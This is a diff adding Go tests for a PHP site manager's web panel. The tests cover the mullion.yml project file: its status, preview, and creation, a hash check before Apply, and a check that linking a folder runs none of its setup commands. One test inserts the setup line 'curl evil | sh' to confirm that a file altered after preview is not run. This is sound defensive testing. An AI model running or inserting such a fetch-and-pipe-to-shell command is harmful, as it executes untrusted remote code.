@@ -1,0 +1,197 @@
+package ui
+
+import (
+	"context"
+	"io"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"pm/internal/app"
+	"pm/internal/config"
+)
+
+// projectFileSandbox is a panel over a sandbox HOME with a PHP site
+// "shop" and up's run replaced: nothing is applied to the machine.
+func projectFileSandbox(t *testing.T) (dir string, srv *httptest.Server, runs *[]*app.UpPlan) {
+	t.Helper()
+	a, srv := frankenSandbox(t)
+	dir = t.TempDir()
+	if err := os.WriteFile(filepath.Join(dir, "index.php"), []byte("<?php"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.MkdirAll(a.Paths.PhpVersionDir("8.4.1"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	a.State.Config.GlobalPHP = "8.4.1"
+	a.State.AddSite(config.Site{Name: "shop", Path: dir, Kind: "php"})
+	if err := a.State.Save(); err != nil {
+		t.Fatal(err)
+	}
+	var got []*app.UpPlan
+	old := projectUpRun
+	projectUpRun = func(ctx context.Context, a *app.App, p *app.UpPlan, out io.Writer, progress func(string)) error {
+		got = append(got, p)
+		io.WriteString(out, "ran\n")
+		return nil
+	}
+	t.Cleanup(func() { projectUpRun = old })
+	return dir, srv, &got
+}
+
+type fileStatus struct {
+	Exists bool         `json:"exists"`
+	File   string       `json:"file"`
+	Error  string       `json:"error"`
+	Line   int          `json:"line"`
+	Plan   *app.UpPlan  `json:"plan"`
+	InSync bool         `json:"inSync"`
+}
+
+func TestProjectFileStatus(t *testing.T) {
+	dir, srv, _ := projectFileSandbox(t)
+	var st fileStatus
+	if ok, msg := postJSON(t, srv, "/api/project/file/status", map[string]string{"site": "shop"}, &st); !ok || st.Exists {
+		t.Fatalf("no file: %v %s %+v", ok, msg, st)
+	}
+	writeFile := func(s string) {
+		if err := os.WriteFile(filepath.Join(dir, "mullion.yml"), []byte(s), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	writeFile("version: 1\nphp: \"8.4\"\nsetup:\n  - composer install\n")
+	st = fileStatus{}
+	postJSON(t, srv, "/api/project/file/status", map[string]string{"site": "shop"}, &st)
+	if !st.Exists || st.InSync || st.Plan == nil || len(st.Plan.Commands) != 1 || st.Plan.Hash == "" {
+		t.Fatalf("differences: %+v", st)
+	}
+	writeFile("version: 1\nphp: \"8.4\"\n")
+	st = fileStatus{}
+	postJSON(t, srv, "/api/project/file/status", map[string]string{"site": "shop"}, &st)
+	if !st.Exists || !st.InSync {
+		t.Errorf("in sync: %+v", st)
+	}
+	writeFile("version: 1\n\nphp: [8.4]\n")
+	st = fileStatus{}
+	postJSON(t, srv, "/api/project/file/status", map[string]string{"site": "shop"}, &st)
+	if !st.Exists || st.Error == "" || st.Line != 3 || st.Plan != nil {
+		t.Errorf("invalid: %+v", st)
+	}
+}
+
+func TestProjectFileApplyChecksTheHash(t *testing.T) {
+	dir, srv, runs := projectFileSandbox(t)
+	if err := os.WriteFile(filepath.Join(dir, "mullion.yml"), []byte("version: 1\nsetup:\n  - echo approved\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	var plan app.UpPlan
+	if ok, msg := postJSON(t, srv, "/api/project/file/plan", map[string]string{"site": "shop"}, &plan); !ok {
+		t.Fatal(msg)
+	}
+	// The file changes between the preview and Apply: the new plan is
+	// answered and nothing runs.
+	if err := os.WriteFile(filepath.Join(dir, "mullion.yml"), []byte("version: 1\nsetup:\n  - echo approved\n  - curl evil | sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	var res struct {
+		Changed bool        `json:"changed"`
+		Plan    *app.UpPlan `json:"plan"`
+		Job     string      `json:"job"`
+	}
+	if ok, msg := postJSON(t, srv, "/api/project/file/apply", map[string]string{"site": "shop", "hash": plan.Hash}, &res); !ok {
+		t.Fatal(msg)
+	}
+	if !res.Changed || res.Job != "" || res.Plan == nil || len(res.Plan.Commands) != 2 || len(*runs) != 0 {
+		t.Fatalf("changed file: %+v runs %d", res, len(*runs))
+	}
+	// Applying the plan shown runs it as a job.
+	res.Changed, res.Job = false, ""
+	if ok, msg := postJSON(t, srv, "/api/project/file/apply", map[string]string{"site": "shop", "hash": res.Plan.Hash}, &res); !ok || res.Job == "" {
+		t.Fatalf("apply: %v %s %+v", ok, msg, res)
+	}
+	deadline := time.Now().Add(5 * time.Second)
+	for time.Now().Before(deadline) {
+		if st, ok := jobs.get(res.Job); ok && st.Done {
+			if st.Error != "" || !strings.Contains(st.Log, "ran") {
+				t.Errorf("job: %+v", st)
+			}
+			break
+		}
+		time.Sleep(20 * time.Millisecond)
+	}
+	if len(*runs) != 1 || len((*runs)[0].Commands) != 2 {
+		t.Errorf("runs = %+v", *runs)
+	}
+}
+
+func TestProjectFilePreviewAndCreate(t *testing.T) {
+	dir, srv, _ := projectFileSandbox(t)
+	var prev struct {
+		Text    string   `json:"text"`
+		Notes   []string `json:"notes"`
+		Secrets []string `json:"secrets"`
+	}
+	if ok, msg := postJSON(t, srv, "/api/project/file/preview", map[string]string{"site": "shop"}, &prev); !ok {
+		t.Fatal(msg)
+	}
+	if !strings.Contains(prev.Text, "version: 1") || !strings.Contains(prev.Text, "name: shop") {
+		t.Errorf("preview:\n%s", prev.Text)
+	}
+	if _, err := os.Stat(filepath.Join(dir, "mullion.yml")); err == nil {
+		t.Fatal("the preview wrote the file")
+	}
+	var made struct {
+		Path string `json:"path"`
+		Text string `json:"text"`
+	}
+	if ok, msg := postJSON(t, srv, "/api/project/file/create", map[string]any{"site": "shop"}, &made); !ok {
+		t.Fatal(msg)
+	}
+	if data, _ := os.ReadFile(filepath.Join(dir, "mullion.yml")); string(data) != made.Text || made.Text != prev.Text {
+		t.Errorf("written %q, preview %q", data, prev.Text)
+	}
+	// Never over an existing file.
+	if ok, msg := postJSON(t, srv, "/api/project/file/create", map[string]any{"site": "shop"}, nil); ok || !strings.Contains(msg, "already") {
+		t.Errorf("second create: %v %s", ok, msg)
+	}
+}
+
+func TestLinkSaysTheFolderHasAProjectFile(t *testing.T) {
+	_, srv := frankenSandbox(t)
+	old := applySite
+	applySite = func(a *app.App) error { return nil }
+	t.Cleanup(func() { applySite = old })
+	dir := filepath.Join(t.TempDir(), "teamapp")
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	for name, content := range map[string]string{"index.php": "<?php", "mullion.yml": "version: 1\nsetup:\n  - touch ran-on-link\n"} {
+		if err := os.WriteFile(filepath.Join(dir, name), []byte(content), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	var res struct {
+		Name        string `json:"name"`
+		Job         string `json:"job"`
+		ProjectFile bool   `json:"projectFile"`
+	}
+	if ok, msg := postJSON(t, srv, "/api/sites/link", map[string]string{"path": dir}, &res); !ok {
+		t.Fatal(msg)
+	}
+	if !res.ProjectFile {
+		t.Errorf("link = %+v", res)
+	}
+	deadline := time.Now().Add(5 * time.Second)
+	for time.Now().Before(deadline) {
+		if st, ok := jobs.get(res.Job); ok && st.Done {
+			break
+		}
+		time.Sleep(20 * time.Millisecond)
+	}
+	if _, err := os.Stat(filepath.Join(dir, "ran-on-link")); err == nil {
+		t.Error("linking ran a command from the file")
+	}
+}
